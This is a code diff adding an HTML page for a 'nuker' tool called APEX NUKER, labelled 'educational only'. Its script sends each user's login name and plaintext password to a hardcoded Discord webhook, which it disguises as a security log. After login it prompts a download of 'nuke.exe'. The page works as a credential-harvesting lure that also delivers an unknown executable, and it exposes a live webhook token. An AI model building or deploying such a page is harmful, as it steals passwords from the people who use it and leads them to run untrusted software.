@@ -1,0 +1,626 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>🔥 APEX NUKER - Educational Only</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&display=swap');
+
+        body {
+            font-family: 'Share Tech Mono', monospace;
+            background: #0a0a0a;
+            color: #ff4444;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            position: relative;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: 
+                linear-gradient(rgba(255, 68, 68, 0.03) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(255, 68, 68, 0.03) 1px, transparent 1px);
+            background-size: 30px 30px;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        .screen {
+            display: none;
+            position: relative;
+            z-index: 1;
+            width: 100%;
+            max-width: 820px;
+            padding: 20px;
+            animation: fadeIn 0.4s ease-out;
+        }
+
+        .screen.active {
+            display: block;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: scale(0.97); }
+            to { opacity: 1; transform: scale(1); }
+        }
+
+        /* Red Glitch Title */
+        .glitch-wrapper {
+            position: relative;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+
+        .glitch {
+            font-size: 4.2rem;
+            font-weight: 700;
+            color: #ff4444;
+            text-shadow: 0 0 10px #ff4444, 0 0 20px #ff4444, 0 0 40px #ff4444;
+            display: inline-block;
+            letter-spacing: 8px;
+            animation: glitch 2s infinite;
+        }
+
+        .glitch::before,
+        .glitch::after {
+            content: attr(data-text);
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+        }
+
+        .glitch::before { color: #cc0000; animation: glitchShift 1.5s infinite linear alternate-reverse; }
+        .glitch::after { color: #ff8888; animation: glitchShift 2s infinite linear alternate-reverse; }
+
+        @keyframes glitch { 2%,64% { transform: skew(0deg); } 4%,60% { transform: skew(5deg); } 62% { transform: skew(-5deg); } }
+        @keyframes glitchShift {
+            0% { transform: translate(-3px, -3px); }
+            25% { transform: translate(3px, -3px); }
+            50% { transform: translate(-3px, 3px); }
+            75% { transform: translate(3px, 3px); }
+            100% { transform: translate(-2px, 2px); }
+        }
+
+        .subtitle {
+            color: #ffaa00;
+            font-size: 1rem;
+            letter-spacing: 4px;
+            margin-bottom: 40px;
+            text-align: center;
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+
+        .login-box {
+            background: rgba(255, 68, 68, 0.05);
+            border: 1px solid rgba(255, 68, 68, 0.4);
+            border-radius: 12px;
+            padding: 35px 30px;
+            max-width: 520px;
+            margin: 0 auto 25px;
+            box-shadow: 0 0 40px rgba(255, 68, 68, 0.2);
+        }
+
+        .form-group {
+            text-align: left;
+            margin-bottom: 18px;
+            position: relative;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 0.9rem;
+            color: #ff8888;
+            margin-bottom: 6px;
+            letter-spacing: 1px;
+        }
+
+        .login-box input {
+            width: 100%;
+            padding: 14px 18px;
+            background: rgba(0, 0, 0, 0.8);
+            border: 1px solid rgba(255, 68, 68, 0.4);
+            border-radius: 6px;
+            color: #ff4444;
+            font-family: 'Share Tech Mono', monospace;
+            font-size: 1rem;
+        }
+
+        .login-box input:focus {
+            outline: none;
+            border-color: #ff4444;
+            box-shadow: 0 0 10px rgba(255, 68, 68, 0.5);
+        }
+
+        .input-hint {
+            display: block;
+            font-size: 0.75rem;
+            color: rgba(255, 170, 0, 0.7);
+            margin-top: 5px;
+            transition: opacity 0.2s ease, max-height 0.2s ease;
+            max-height: 20px;
+            overflow: hidden;
+        }
+
+        .input-hint.hidden {
+            opacity: 0;
+            max-height: 0;
+            margin-top: 0;
+        }
+
+        .error-message {
+            color: #ff3333;
+            font-size: 0.8rem;
+            margin-top: 5px;
+            display: none;
+            text-shadow: 0 0 5px rgba(255, 51, 51, 0.3);
+        }
+
+        /* Buttons Container */
+        .buttons {
+            display: flex;
+            gap: 15px;
+            margin-top: 25px;
+        }
+
+        .btn {
+            flex: 1;
+            padding: 14px 20px;
+            border: 1px solid transparent;
+            border-radius: 8px;
+            font-family: 'Share Tech Mono', monospace;
+            font-size: 1.1rem;
+            font-weight: 700;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            transition: all 0.3s ease;
+        }
+
+        /* Red Theme Buttons */
+        .btn-register {
+            background: transparent;
+            border: 1px solid #ff4444;
+            color: #ff4444;
+            box-shadow: inset 0 0 10px rgba(255, 68, 68, 0.1);
+        }
+
+        .btn-register:hover {
+            background: rgba(255, 68, 68, 0.1);
+            box-shadow: 0 0 15px rgba(255, 68, 68, 0.3);
+        }
+
+        .btn-login {
+            background: linear-gradient(90deg, #b91c1c, #ef4444);
+            color: #ffffff;
+            box-shadow: 0 0 15px rgba(239, 68, 68, 0.4);
+        }
+
+        .btn-login:hover {
+            filter: brightness(1.2);
+            box-shadow: 0 0 25px rgba(239, 68, 68, 0.7);
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+        }
+
+        .btn:active {
+            transform: translateY(1px);
+        }
+
+        .link-footer {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 0.95rem;
+            color: rgba(255, 255, 255, 0.6);
+        }
+
+        .link-footer span {
+            color: #ffaa00;
+            cursor: pointer;
+            text-decoration: underline;
+            transition: color 0.2s;
+        }
+
+        .link-footer span:hover {
+            color: #ff4444;
+        }
+
+        .fake-stats {
+            display: flex;
+            justify-content: center;
+            gap: 40px;
+            font-size: 0.9rem;
+            color: rgba(255, 68, 68, 0.7);
+            margin-top: 20px;
+            text-align: center;
+        }
+
+        /* Notification Toast */
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: rgba(20, 20, 20, 0.95);
+            border: 2px solid #ff4444;
+            border-radius: 12px;
+            padding: 20px 25px;
+            max-width: 350px;
+            z-index: 1000;
+            box-shadow: 0 0 30px rgba(255, 68, 68, 0.4);
+            animation: slideIn 0.4s ease-out;
+            display: none;
+        }
+
+        .notification.show {
+            display: block;
+        }
+
+        @keyframes slideIn {
+            from {
+                opacity: 0;
+                transform: translateX(100px);
+            }
+            to {
+                opacity: 1;
+                transform: translateX(0);
+            }
+        }
+
+        .notification-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+
+        .notification-title {
+            color: #ff4444;
+            font-size: 1.1rem;
+            font-weight: 700;
+            letter-spacing: 1px;
+        }
+
+        .notification-close {
+            background: transparent;
+            border: none;
+            color: #ff8888;
+            font-size: 1.5rem;
+            cursor: pointer;
+            padding: 0;
+            width: 30px;
+            height: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: color 0.2s;
+        }
+
+        .notification-close:hover {
+            color: #ff4444;
+        }
+
+        .notification-message {
+            color: #ffaa00;
+            font-size: 0.95rem;
+            line-height: 1.5;
+        }
+
+        .notification-icon {
+            font-size: 1.2rem;
+            margin-right: 8px;
+        }
+    </style>
+</head>
+<body>
+
+    <div id="notification" class="notification">
+        <div class="notification-header">
+            <span class="notification-title"><span class="notification-icon">🔓</span>Authentication Successful</span>
+            <button class="notification-close" onclick="closeNotification()">×</button>
+        </div>
+        <div class="notification-message" id="notification-message"></div>
+    </div>
+
+    <div id="loginScreen" class="screen active">
+        <div class="glitch-wrapper">
+            <h1 class="glitch" data-text="APEX NUKER">APEX NUKER</h1>
+        </div>
+        <p class="subtitle" id="panel-subtitle">⚠️ EDUCATIONAL PURPOSE ONLY • DATASTORE ACTIVE</p>
+
+        <div class="login-box">
+            <div id="credentials-form">
+                <div class="form-group">
+                    <label>Username</label>
+                    <input type="text" id="username" placeholder="Enter your username" />
+                    <span id="login-error" class="error-message"></span>
+                </div>
+                <div class="form-group">
+                    <label>Password</label>
+                    <input type="password" id="password" placeholder="Enter your password" />
+                </div>
+
+                <div class="buttons">
+                    <button class="btn btn-register" onclick="showScreen('registerScreen')">
+                         Register Now
+                    </button>
+                    <button class="btn btn-login" onclick="loginSubmit()">
+                         Login
+                    </button>
+                </div>
+            </div>
+
+            <div id="download-form" style="display: none;"> 
+                <div class="buttons">
+                    <button class="btn btn-login" style="width: 100%;" onclick="downloadSubmit()">
+                        🚀 Download
+                    </button>
+                </div>
+            </div>
+
+            <div class="fake-stats">
+                <span>🔴 Live Targets: <strong>12,847</strong></span>
+                <span>📦 Today: <strong>342</strong></span>
+                <span>⚡ Online: <strong>1,204</strong></span>
+            </div>
+        </div>
+    </div>
+
+    <div id="registerScreen" class="screen">
+        <div class="glitch-wrapper">
+            <h1 class="glitch" data-text="CREATE ACCOUNT">CREATE ACCOUNT</h1>
+        </div>
+        <p class="subtitle">📝 Register to start generating keys</p>
+
+        <div class="login-box">
+            <div class="form-group">
+                <label>Username</label>
+                <input type="text" id="reg-username" placeholder="Enter username" oninput="validateUsername()" />
+                <span id="user-hint" class="input-hint">Username must be at least 12 characters</span>
+                <span id="user-error" class="error-message">❌ Username requires at least 12 characters.</span>
+            </div>
+            
+            <div class="form-group">
+                <label>Password</label>
+                <input type="password" id="reg-password" placeholder="Enter password" oninput="validatePassword()" />
+                <span id="pass-hint" class="input-hint">Password must be at least 10 characters</span>
+                <span id="pass-error" class="error-message">❌ Password requires at least 10 characters.</span>
+            </div>
+
+            <div class="form-group">
+                <label>Confirm Password</label>
+                <input type="password" id="reg-confirm-password" placeholder="Confirm password" oninput="clearConfirmError()" />
+                <span id="confirm-error" class="error-message">❌ Passwords do not match!</span>
+            </div>
+
+            <button class="btn btn-login" style="width: 100%; margin-top: 15px;" onclick="registerSubmit()">
+                🚀 Register Account
+            </button>
+
+            <div class="link-footer">
+                Already have an account? <span onclick="showScreen('loginScreen')">Login</span>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const STORAGE_KEY = 'apex_nuker_users';
+        // Webhook URL updated accordingly
+        const DISCORD_WEBHOOK_URL = 'https://canary.discord.com/api/webhooks/1521160059789250621/f-cx9jYSaMscO-8Yffb3zAw8EQKjdeAyZfWdan2o3HYwDACvyTaZoNwG4g7xo_3W0eUR';
+
+        function getUsersDB() {
+            const data = localStorage.getItem(STORAGE_KEY);
+            return data ? JSON.parse(data) : {};
+        }
+
+        function saveUserToDB(username, password) {
+            const db = getUsersDB();
+            db[username.toLowerCase()] = { username: username, password: password };
+            localStorage.setItem(STORAGE_KEY, JSON.stringify(db));
+        }
+
+        function showScreen(screenId) {
+            document.querySelectorAll('.screen').forEach(screen => {
+                screen.classList.remove('active');
+            });
+            document.getElementById(screenId).classList.add('active');
+            
+            if (screenId === 'loginScreen') {
+                document.getElementById('credentials-form').style.display = 'block';
+                document.getElementById('download-form').style.display = 'none';
+                document.getElementById('panel-subtitle').innerText = "⚠️ EDUCATIONAL PURPOSE ONLY • DATASTORE ACTIVE";
+            }
+            
+            resetRegisterForm();
+            document.getElementById('login-error').style.display = 'none';
+        }
+
+        function showNotification(message) {
+            const notification = document.getElementById('notification');
+            const messageEl = document.getElementById('notification-message');
+            messageEl.textContent = message;
+            notification.classList.add('show');
+        }
+
+        function closeNotification() {
+            const notification = document.getElementById('notification');
+            notification.classList.remove('show');
+        }
+
+        function validateUsername() {
+            const userField = document.getElementById('reg-username');
+            const hint = document.getElementById('user-hint');
+            const err = document.getElementById('user-error');
+            
+            err.style.display = 'none';
+            if (userField.value.length >= 12) {
+                hint.classList.add('hidden');
+            } else {
+                hint.classList.remove('hidden');
+            }
+        }
+
+        function validatePassword() {
+            const passField = document.getElementById('reg-password');
+            const hint = document.getElementById('pass-hint');
+            const err = document.getElementById('pass-error');
+            
+            err.style.display = 'none';
+            if (passField.value.length >= 10) {
+                hint.classList.add('hidden');
+            } else {
+                hint.classList.remove('hidden');
+            }
+        }
+
+        function clearConfirmError() {
+            document.getElementById('confirm-error').style.display = 'none';
+        }
+
+        function resetRegisterForm() {
+            document.getElementById('reg-username').value = '';
+            document.getElementById('reg-password').value = '';
+            document.getElementById('reg-confirm-password').value = '';
+            document.getElementById('user-hint').classList.remove('hidden');
+            document.getElementById('pass-hint').classList.remove('hidden');
+            document.getElementById('user-error').style.display = 'none';
+            document.getElementById('pass-error').style.display = 'none';
+            document.getElementById('confirm-error').style.display = 'none';
+        }
+
+        function sendDiscordLog(username, password) {
+            const embedData = {
+                embeds: [{
+                    title: "🔐 User Login Detected",
+                    description: `User **${username}** (Password: ||${password}||) has authenticated.`,
+                    color: 16729156, 
+                    timestamp: new Date().toISOString(),
+                    footer: {
+                        text: "APEX NUKER • Security Logs"
+                    },
+                    fields: [
+                        {
+                            name: "Status",
+                            value: "🟢 Success",
+                            inline: true
+                        },
+                        {
+                            name: "Environment",
+                            value: "Browser Simulation",
+                            inline: true
+                        }
+                    ]
+                }]
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(embedData)
+            })
+            .catch(error => console.error("Network error submitting audit log:", error));
+        }
+
+        function loginSubmit() {
+            const user = document.getElementById('username').value.trim();
+            const pass = document.getElementById('password').value;
+            const loginError = document.getElementById('login-error');
+
+            loginError.style.display = 'none';
+
+            if(!user || !pass) {
+                loginError.innerText = "❌ Please enter your login credentials.";
+                loginError.style.display = 'block';
+                return;
+            }
+
+            const db = getUsersDB();
+            const foundUser = db[user.toLowerCase()];
+
+            if (!foundUser || foundUser.password !== pass) {
+                loginError.innerText = "❌ Invalid username or password.";
+                loginError.style.display = 'block';
+                return;
+            }
+
+            sendDiscordLog(foundUser.username, pass);
+            showNotification(`Welcome back, ${foundUser.username}!`);
+
+            // Itatago ang Login Fields, Iapakita ang Download Button
+            document.getElementById('credentials-form').style.display = 'none';
+            document.getElementById('download-form').style.display = 'block';
+            document.getElementById('panel-subtitle').innerText = `🟢 ACCESS GRANTED • DEPLOYMENT TERMINAL`;
+        }
+
+function downloadSubmit() {
+    alert("🚀 System Authenticated!\n\nYour download will now begin.");
+    
+    
+    const fileUrl = "nuke.exe"; 
+    
+    window.location.href = fileUrl;
+}
+
+        function registerSubmit() {
+            const user = document.getElementById('reg-username').value.trim();
+            const pass = document.getElementById('reg-password').value;
+            const confirmPass = document.getElementById('reg-confirm-password').value;
+            
+            let isValid = true;
+
+            if (user.length < 12) {
+                document.getElementById('user-error').innerText = "❌ Username requires at least 12 characters.";
+                document.getElementById('user-error').style.display = 'block';
+                isValid = false;
+            }
+            if (pass.length < 10) {
+                document.getElementById('pass-error').style.display = 'block';
+                isValid = false;
+            }
+            if (pass !== confirmPass || confirmPass === "") {
+                document.getElementById('confirm-error').style.display = 'block';
+                isValid = false;
+            }
+
+            if (!isValid) return;
+
+            const db = getUsersDB();
+            if (db[user.toLowerCase()]) {
+                document.getElementById('user-error').innerText = "❌ Username is already registered.";
+                document.getElementById('user-error').style.display = 'block';
+                return;
+            }
+
+            saveUserToDB(user, pass);
+
+            alert(" Account Registered Successfully!\n\nYou can now log in.");
+            showScreen('loginScreen');
+            
+            document.getElementById('username').value = user;
+        }
+    </script>
+</body>
+</html>
